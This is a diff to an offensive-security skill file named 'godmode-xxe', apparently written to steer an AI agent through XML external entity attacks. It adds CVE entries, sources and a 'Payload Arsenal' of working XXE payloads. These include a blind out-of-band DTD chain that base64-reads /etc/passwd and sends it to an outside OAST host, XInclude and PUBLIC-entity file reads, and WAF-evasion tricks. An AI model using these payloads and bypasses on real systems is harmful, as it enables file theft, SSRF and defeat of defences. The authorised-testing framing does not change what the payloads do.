@@ -1,7 +1,7 @@
 ---
 name: godmode-xxe
 description: "XML external entity injection for authorized web and API testing: detect and exploit classic in-band, error-based, blind, and out-of-band (OOB) XXE for file read, SSRF, and data exfiltration. Covers general vs parameter entities, external DTD exfiltration, OOB over DNS/HTTP (OAST), error-based leakage, XInclude (when you don't control the DOCTYPE), and XXE in file/document formats — SVG, DOCX/XLSX/office OOXML, SOAP, SAML/SSO responses, RSS, and SVG uploads. Includes billion-laughs/DoS notes (gated) and local DTD reuse for exfil when outbound is blocked. Load whenever the app parses XML you influence — API bodies (XML/SOAP), SAML/SSO assertions, file uploads (SVG/DOCX/XLSX), config imports, or any `Content-Type: application/xml`/`text/xml` endpoint."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API / XML parser"
@@ -76,6 +76,28 @@ sources:
     kind: advisory
   - title: "HackTricks — XXE / XEE"
     url: "https://book.hacktricks.xyz/pentesting-web/xxe-xee-xml-external-entity"
+    kind: research
+  - title: "Apache Tika — oss-security advisory CVE-2025-54988 (XXE in PDF XFA parser)"
+    url: "https://openwall.com/lists/oss-security/2025/08/20/3"
+    date: "2025-08"
+    kind: advisory
+  - title: "NVD — CVE-2025-54988 (Apache Tika PDF/XFA XXE)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-54988"
+    date: "2025-08"
+    kind: cve
+  - title: "Apache Tika — security advisories (CVE-2025-54988 / CVE-2025-66516)"
+    url: "https://tika.apache.org/security.html"
+    date: "2025"
+    kind: advisory
+  - title: "NVD — CVE-2024-22024 (Ivanti Connect Secure SAML XXE)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2024-22024"
+    date: "2024-02"
+    kind: cve
+  - title: "PT Swarm — Impossible XXE in PHP (parameter-entity filter & XML_PARSE_NONET bypass)"
+    url: "https://swarm.ptsecurity.com/impossible-xxe-in-php/"
+    kind: research
+  - title: "GoSecure — Exploitation of XXE using local DTD files"
+    url: "https://gosecure.net/blog/2019/07/16/automating-local-dtd-discovery-for-xxe-exploitation/"
     kind: research
 ---
 
@@ -255,29 +277,57 @@ Keep dated and sourced; verify versions against vendor advisories before reporti
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
+| 2025-08 | **CVE-2025-54988 — XXE via PDF XFA (XML Forms Architecture)** | Apache Tika `tika-parser-pdf-module` 1.13–3.2.1 (pdf-module from 2.0.0) | A crafted XFA section in a PDF reaches the XML parser → XXE file read/SSRF; fix 3.2.2; reporters: Amazon (Jain/Shafranovich) — oss-security / Apache advisory. **The new attack surface is a non-XML file (PDF) carrying XML.** |
+| 2025-11 | **CVE-2025-66516 — XXE (superset of CVE-2025-54988)** | Apache Tika `tika-core` 1.13–3.2.1, `tika-parsers` 1.13–1.28.5 | Maintainers found the XFA/legacy-parser XXE reaches beyond the pdf module; fix `tika-core` 3.2.2 — Apache advisory / CSO Online |
+| 2024-02 | **CVE-2024-22024 — SAML XXE (SAMLRequest in `saml-sso.cgi`)** | Ivanti Connect Secure / Policy Secure / ZTA | CVSS 8.3; incorrect fix of CVE-2024-21893; mass-scanned; access to restricted resources — Ivanti / watchTowr / NCSC-IE |
 | 2024-05 | **CVE-2024-30043 — URL-parsing-confusion XXE** | Microsoft SharePoint Server & cloud | File read as Farm Service account, SSRF, NTLM relay; OOB works despite an exception — ZDI |
 | 2024-06 | **CVE-2024-34102 "CosmicSting" — unauth XXE → RCE** | Adobe Commerce/Magento < 2.4.7-p1 | CVSS 9.8; nested XXE via REST, chained to RCE; mass-exploited in the wild — NVD/vendor |
 | 2024-12 | **CVE-2024-52596 — XXE in SAMLResponse parsing** | SimpleSAMLphp `xml-common` | Untrusted SAML XML triggers XXE; OOB file theft possible — SimpleSAMLphp advisory |
 | 2024-12 | **CVE-2024-52806 — XXE in SAML2 library** | SimpleSAMLphp `saml2` | Same class; fixed 4.6.14 / 5.0.0-alpha.18 — vendor advisory |
 | 2024 | **CVE-2024-46455 — XXE in document processing** | Unstructured (doc-parsing lib) | Parsing attacker documents resolves external entities — NVD |
+| ongoing | **PHP "impossible XXE" — parameter-entity filter & `XML_PARSE_NONET` bypass** | PHP/libxml apps that filter DOCTYPE *nodes* or only block `http://` egress | Parameter entities fire during parse *before* a node-level filter runs; `XML_PARSE_NONET` only blocks `http:` → use `ftp:`/`php://`/local DTD to still exfil — PT Swarm |
 | ongoing | **Local DTD reuse for exfil when egress is blocked** | hardened parsers, no outbound | Override a parameter entity in an on-disk DTD to leak via error — GoSecure/PortSwigger |
 
 Confirm each CVE/number and affected versions against NVD or the vendor advisory before reporting — never invent.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Payload Arsenal
+
+The payloads above cover the common path. The **full, copy-paste arsenal** — every XXE class (internal/canary, in-band file read & SSRF, error-based, OOB over HTTP/FTP/DNS, parameter-entity external DTDs, local-DTD-reuse exfil, XInclude, per-scheme wrappers) and every delivery format (SVG, DOCX/XLSX/PPTX OOXML, SOAP, SAML, RSS/Atom, UBL/e-invoice, PDF/XFA) plus per-parser quirks (libxml2, Xerces/Java, MSXML/.NET, Expat/Python, Nokogiri) — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it for the exhaustive set against a specific parser/format.
+
+High-signal selection:
 
 ```xml
-<!-- UTF-16 / alternate encoding to dodge signature WAFs -->
-<?xml version="1.0" encoding="UTF-16"?> ...   (submit the body actually encoded as UTF-16)
+<!-- Blind OOB via external parameter-entity DTD (the workhorse) -->
+<?xml version="1.0"?>
+<!DOCTYPE r [<!ENTITY % ext SYSTEM "http://<id>.oast.site/x.dtd"> %ext;]><r>x</r>
+<!-- ...with x.dtd: -->
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://<id>.oast.site/?x=%file;'>">
+%eval; %exfil;
+```
+```xml
+<!-- SYSTEM filtered → PUBLIC (identical semantics, different keyword) -->
+<!DOCTYPE r [<!ENTITY xxe PUBLIC "-//x//y" "file:///etc/hostname">]><r>&xxe;</r>
+<!-- DOCTYPE blocked → XInclude on server-built XML -->
+<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>
+```
+
+## WAF / Filter / Defense Bypass
+
+Each bypass is tied to the defense it defeats; the **full Bypass Playbook** — encoding (UTF-16/UTF-7/EBCDIC, BOM), keyword obfuscation, `SYSTEM`→`PUBLIC`, scheme swaps for egress filters, nested/param-entity indirection, local-DTD reuse, OOXML/SVG/SAML delivery tricks, and the PHP `XML_PARSE_NONET`/node-filter bypasses — is in [`bypasses.md`](bypasses.md).
+
+```xml
+<!-- UTF-16 / UTF-7 / alternate encoding to dodge signature WAFs (submit body actually in that encoding) -->
+<?xml version="1.0" encoding="UTF-16"?> ...
 <!-- entity/param-entity indirection instead of a literal file:// in the body -->
 <!-- base64 via php://filter to avoid < & > breaking the document AND to dodge keyword filters -->
-<!-- for "DOCTYPE blocked" => XInclude (above); for "SYSTEM blocked" => try PUBLIC -->
+<!-- "DOCTYPE blocked" => XInclude ; "SYSTEM blocked" => PUBLIC ; "http: egress blocked" => ftp:/jar:/local DTD -->
 <!ENTITY xxe PUBLIC "any" "file:///etc/passwd">
 ```
 
-Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTITY`) and to the parser (libxml2/Xerces/MSXML/.NET). Full set in `godmode-waf-bypass`.
+Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTITY`) and to the parser (libxml2/Xerces/MSXML/.NET). Cross-surface WAF evasion lives in `godmode-waf-bypass`.
 
 ---
 
@@ -339,5 +389,8 @@ Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTI
 - OWASP WSTG — XML Injection; OWASP XXE Prevention Cheat Sheet — https://owasp.org
 - PayloadsAllTheThings — XXE Injection — https://github.com/swisskyrepo/PayloadsAllTheThings
 - ZDI — CVE-2024-30043 SharePoint XXE — https://www.zerodayinitiative.com/blog/2024/5/29/cve-2024-30043-abusing-url-parsing-confusion-to-exploit-xxe-on-sharepoint-server-and-cloud
-- CVEs — CVE-2024-34102 (CosmicSting), CVE-2024-52596 / CVE-2024-52806 (SimpleSAMLphp), CVE-2024-46455 — see NVD / vendor advisories
+- CVEs — CVE-2025-54988 / CVE-2025-66516 (Apache Tika PDF/XFA XXE), CVE-2024-34102 (CosmicSting), CVE-2024-22024 (Ivanti SAML XXE), CVE-2024-52596 / CVE-2024-52806 (SimpleSAMLphp), CVE-2024-46455 — see NVD / vendor advisories
+- Apache Tika security advisories — https://tika.apache.org/security.html
+- PT Swarm — Impossible XXE in PHP — https://swarm.ptsecurity.com/impossible-xxe-in-php/
 - HackTricks — XXE — https://book.hacktricks.xyz/pentesting-web/xxe-xee-xml-external-entity
+- Companion files in this folder: [`arsenal.md`](arsenal.md), [`bypasses.md`](bypasses.md)
